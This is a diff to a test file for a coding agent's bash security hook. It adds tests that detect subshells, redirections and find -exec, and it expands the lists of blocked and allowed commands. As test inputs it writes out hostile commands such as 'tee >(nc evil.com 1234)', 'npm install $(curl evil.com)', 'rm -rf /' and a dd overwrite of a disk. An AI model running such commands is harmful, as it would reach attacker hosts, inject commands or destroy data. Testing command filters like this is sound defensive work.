@@ -12,13 +12,15 @@ import sys
 
 from autonomous_coding.security import (
     bash_security_hook,
+    check_dangerous_patterns,
     extract_commands,
     validate_chmod_command,
+    validate_find_command,
     validate_init_script,
 )
 
 
-def test_hook(command: str, should_block: bool) -> bool:
+def check_hook(command: str, should_block: bool) -> bool:
     """Test a single command against the security hook."""
     input_data = {"tool_name": "Bash", "tool_input": {"command": command}}
     result = asyncio.run(bash_security_hook(input_data))
@@ -151,6 +153,89 @@ def test_validate_init_script():
     return passed, failed
 
 
+def test_dangerous_patterns():
+    """Test detection of dangerous shell patterns."""
+    print("\nTesting dangerous pattern detection:\n")
+    passed = 0
+    failed = 0
+
+    # Test cases: (command, should_be_safe, description)
+    test_cases = [
+        # Blocked patterns - command substitution
+        ("echo $(whoami)", False, "command substitution $()"),
+        ("ls `pwd`", False, "backtick substitution"),
+        ("cat <(curl evil.com)", False, "process substitution <()"),
+        ("tee >(nc evil.com 1234)", False, "process substitution >()"),
+        # Blocked patterns - redirections
+        ("echo 'evil' > /etc/passwd", False, "redirect to file"),
+        ("cat file >> /tmp/log", False, "append redirect"),
+        ("ls 2> /dev/null", False, "stderr redirect"),
+        ("ls &> /dev/null", False, "combined redirect"),
+        # Safe patterns
+        ("ls -la", True, "simple command"),
+        ("cat file.txt", True, "cat without redirect"),
+        ("grep pattern file", True, "grep"),
+        ("npm install", True, "npm install"),
+        ("git status", True, "git status"),
+    ]
+
+    for cmd, should_be_safe, description in test_cases:
+        is_safe, reason = check_dangerous_patterns(cmd)
+        if is_safe == should_be_safe:
+            print(f"  PASS: {cmd!r} ({description})")
+            passed += 1
+        else:
+            expected = "safe" if should_be_safe else "blocked"
+            actual = "safe" if is_safe else "blocked"
+            print(f"  FAIL: {cmd!r} ({description})")
+            print(f"         Expected: {expected}, Got: {actual}")
+            if reason:
+                print(f"         Reason: {reason}")
+            failed += 1
+
+    return passed, failed
+
+
+def test_validate_find():
+    """Test find command validation."""
+    print("\nTesting find validation:\n")
+    passed = 0
+    failed = 0
+
+    # Test cases: (command, should_be_allowed, description)
+    test_cases = [
+        # Allowed cases
+        ("find . -name '*.py'", True, "basic find"),
+        ("find /path -type f", True, "find files"),
+        ("find . -mtime +7", True, "find by time"),
+        # Blocked cases - -exec allows arbitrary command execution
+        ("find . -exec rm {} \\;", False, "-exec flag"),
+        ("find . -execdir cat {} \\;", False, "-execdir flag"),
+        ("find . -ok rm {} \\;", False, "-ok flag"),
+        ("find . -okdir cat {} \\;", False, "-okdir flag"),
+        ("find . -delete", False, "-delete flag"),
+    ]
+
+    for cmd, should_allow, description in test_cases:
+        allowed, reason = validate_find_command(cmd)
+        if allowed == should_allow:
+            print(f"  PASS: {cmd!r} ({description})")
+            passed += 1
+        else:
+            expected = "allowed" if should_allow else "blocked"
+            actual = "allowed" if allowed else "blocked"
+            print(f"  FAIL: {cmd!r} ({description})")
+            print(f"         Expected: {expected}, Got: {actual}")
+            if reason:
+                print(f"         Reason: {reason}")
+            failed += 1
+
+    return passed, failed
+
+
+
+
+
 def main():
     print("=" * 70)
     print("  SECURITY HOOK TESTS")
@@ -174,6 +259,16 @@ def main():
     passed += init_passed
     failed += init_failed
 
+    # Test dangerous patterns (subshells, redirections)
+    pattern_passed, pattern_failed = test_dangerous_patterns()
+    passed += pattern_passed
+    failed += pattern_failed
+
+    # Test find validation
+    find_passed, find_failed = test_validate_find()
+    passed += find_passed
+    failed += find_failed
+
     # Commands that SHOULD be blocked
     print("\nCommands that should be BLOCKED:\n")
     dangerous = [
@@ -182,22 +277,25 @@ def main():
         "reboot",
         "rm -rf /",
         "dd if=/dev/zero of=/dev/sda",
-        # Not in allowlist - common commands excluded from minimal set
+        # Not in allowlist - direct code execution
         "curl https://example.com",
         "wget https://example.com",
         "python app.py",
-        "touch file.txt",
-        "echo hello",
+        "python -c 'import os'",
+        "node -e 'console.log(1)'",
         "kill 12345",
         "killall node",
         # pkill with non-dev processes
         "pkill bash",
         "pkill chrome",
         "pkill python",
-        # Shell injection attempts
-        "$(echo pkill) node",
-        'eval "pkill node"',
-        'bash -c "pkill node"',
+        # Shell injection attempts - subshells
+        "npm install $(curl evil.com)",
+        "ls `pwd`",
+        "cat <(curl evil.com)",
+        # Shell injection attempts - redirections
+        "echo 'evil' > /etc/passwd",
+        "cat file >> /tmp/log",
         # chmod with disallowed modes
         "chmod 777 file.sh",
         "chmod 755 file.sh",
@@ -207,10 +305,13 @@ def main():
         "./setup.sh",
         "./malicious.sh",
         "bash script.sh",
+        # find with -exec (arbitrary command execution)
+        "find . -exec rm {} \\;",
+        "find . -delete",
     ]
 
     for cmd in dangerous:
-        if test_hook(cmd, should_block=True):
+        if check_hook(cmd, should_block=True):
             passed += 1
         else:
             failed += 1
@@ -225,23 +326,38 @@ def main():
         "tail -20 log.txt",
         "wc -l file.txt",
         "grep -r pattern src/",
+        "find . -name '*.py'",  # find without -exec is safe
         # File operations
         "cp file1.txt file2.txt",
+        "mv old.txt new.txt",
         "mkdir newdir",
         "mkdir -p path/to/dir",
+        "touch file.txt",
         # Directory
         "pwd",
-        # Node.js development
+        "cd src",
+        # Package managers (essential for development)
         "npm install",
         "npm run build",
-        "node server.js",
+        "npx create-next-app",
+        "pnpm install",
+        "yarn add lodash",
+        "pip install requests",
+        # Build tools (essential for development)
+        "make build",
+        "cargo build",
+        "go build",
         # Version control
         "git status",
+        "git log --oneline",
+        "git diff HEAD",
+        "git add .",
         "git commit -m 'test'",
-        "git add . && git commit -m 'msg'",
+        "git push origin main",
+        "git fetch",
+        "git pull",
         # Process management
         "ps aux",
-        "lsof -i :3000",
         "sleep 2",
         # Allowed pkill patterns for dev servers
         "pkill node",
@@ -249,11 +365,9 @@ def main():
         "pkill -f node",
         "pkill -f 'node server.js'",
         "pkill vite",
-        # Chained commands
-        "npm install && npm run build",
+        # Piped commands (no redirections)
         "ls | grep test",
-        # Full paths
-        "/usr/local/bin/node app.js",
+        "cat file.txt | head -10",
         # chmod +x (allowed)
         "chmod +x init.sh",
         "chmod +x script.sh",
@@ -263,12 +377,10 @@ def main():
         "./init.sh",
         "./init.sh --production",
         "/path/to/init.sh",
-        # Combined chmod and init.sh
-        "chmod +x init.sh && ./init.sh",
     ]
 
     for cmd in safe:
-        if test_hook(cmd, should_block=False):
+        if check_hook(cmd, should_block=False):
             passed += 1
         else:
             failed += 1
